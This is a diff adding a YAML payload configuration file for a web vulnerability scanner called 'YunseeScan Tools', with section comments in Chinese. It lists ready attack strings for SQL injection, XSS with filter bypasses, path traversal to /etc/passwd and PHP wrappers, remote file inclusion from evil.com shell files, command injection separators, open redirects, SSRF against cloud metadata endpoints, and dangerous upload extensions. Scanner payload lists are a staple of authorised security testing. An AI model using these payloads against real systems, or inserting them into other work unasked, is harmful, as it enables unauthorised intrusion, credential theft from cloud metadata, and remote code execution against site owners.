@@ -1,0 +1,140 @@
+# YunseeScan Tools 载荷配置文件
+
+# SQL注入载荷
+sql_injection:
+  basic:
+    - "'"
+    - "''"
+    - "`"
+    - "``"
+    - ","
+    - "\""
+    - "\\"
+    - "%27"
+    - "%25%27"
+    - "%60"
+    - "%5C"
+  union:
+    - "' UNION SELECT NULL--"
+    - "' UNION SELECT NULL,NULL--"
+    - "' UNION SELECT NULL,NULL,NULL--"
+    - "') UNION SELECT NULL--"
+    - "') UNION SELECT NULL,NULL--"
+  boolean:
+    - "' AND 1=1--"
+    - "' AND 1=2--"
+    - "' OR 1=1--"
+    - "' OR 1=2--"
+  time_based:
+    - "' AND (SELECT * FROM (SELECT(SLEEP(5)))a)--"
+    - "' WAITFOR DELAY '00:00:05'--"
+    - "' AND 1=(SELECT COUNT(*) FROM tabname); WAITFOR DELAY '00:00:05'--"
+
+# XSS载荷
+xss:
+  basic:
+    - "<script>alert('XSS')</script>"
+    - "<img src=x onerror=alert('XSS')>"
+    - "<svg onload=alert('XSS')>"
+    - "javascript:alert('XSS')"
+    - "data:text/html,<script>alert('XSS')</script>"
+  encoded:
+    - "&#60;script&#62;alert('XSS')&#60;/script&#62;"
+    - "%3Cscript%3Ealert('XSS')%3C/script%3E"
+    - "\\u003Cscript\\u003Ealert('XSS')\\u003C/script\\u003E"
+  bypass:
+    - "<ScRiPt>alert('XSS')</ScRiPt>"
+    - "<script>alert(String.fromCharCode(88,83,83))</script>"
+    - "<script>eval('ale'+'rt(\"XSS\")')</script>"
+
+# 文件包含载荷
+lfi:
+  basic:
+    - "../../../etc/passwd"
+    - "..\\..\\..\\windows\\system32\\drivers\\etc\\hosts"
+    - "....//....//....//etc/passwd"
+    - "..%2F..%2F..%2Fetc%2Fpasswd"
+  php_wrappers:
+    - "php://filter/convert.base64-encode/resource=index.php"
+    - "php://input"
+    - "data://text/plain;base64,PD9waHAgc3lzdGVtKCJscyIpOz8+"
+  encoding:
+    - "%2e%2e%2f%2e%2e%2f%2e%2e%2fetc%2fpasswd"
+    - "..%252f..%252f..%252fetc%252fpasswd"
+
+# 远程文件包含载荷
+rfi:
+  basic:
+    - "http://evil.com/shell.txt"
+    - "https://evil.com/shell.php"
+    - "ftp://evil.com/shell.txt"
+  data_uri:
+    - "data://text/plain,<?php system('ls'); ?>"
+    - "data://text/plain;base64,PD9waHAgc3lzdGVtKCJscyIpOz8+"
+
+# 命令注入载荷
+command_injection:
+  basic:
+    - "; ls"
+    - "| ls"
+    - "& ls"
+    - "&& ls"
+    - "|| ls"
+    - "`ls`"
+    - "$(ls)"
+  windows:
+    - "; dir"
+    - "| dir"
+    - "& dir"
+    - "&& dir"
+    - "|| dir"
+    - "`dir`"
+    - "$(dir)"
+
+# 开放重定向载荷
+open_redirect:
+  basic:
+    - "https://evil.com"
+    - "//evil.com"
+    - "javascript:window.location='https://evil.com'"
+  encoded:
+    - "%68%74%74%70%73%3a%2f%2f%65%76%69%6c%2e%63%6f%6d"
+    - "&#104;&#116;&#116;&#112;&#115;&#58;&#47;&#47;&#101;&#118;&#105;&#108;&#46;&#99;&#111;&#109"
+
+# SSRF载荷
+ssrf:
+  basic:
+    - "http://127.0.0.1"
+    - "http://localhost"
+    - "http://0.0.0.0"
+    - "http://[::1]"
+  internal:
+    - "http://127.0.0.1:22"
+    - "http://127.0.0.1:3306"
+    - "http://127.0.0.1:6379"
+    - "http://127.0.0.1:8080"
+  cloud:
+    - "http://169.254.169.254/latest/meta-data/"
+    - "http://169.254.169.254/latest/user-data/"
+    - "http://metadata.google.internal/"
+    - "http://169.254.169.254/metadata/v1/"
+
+# 文件上传载荷
+file_upload:
+  extensions:
+    - ".php"
+    - ".php3"
+    - ".php4"
+    - ".php5"
+    - ".phtml"
+    - ".jsp"
+    - ".asp"
+    - ".aspx"
+    - ".exe"
+    - ".bat"
+    - ".sh"
+  content_types:
+    - "application/x-php"
+    - "application/x-httpd-php"
+    - "text/php"
+    - "application/x-executable" 
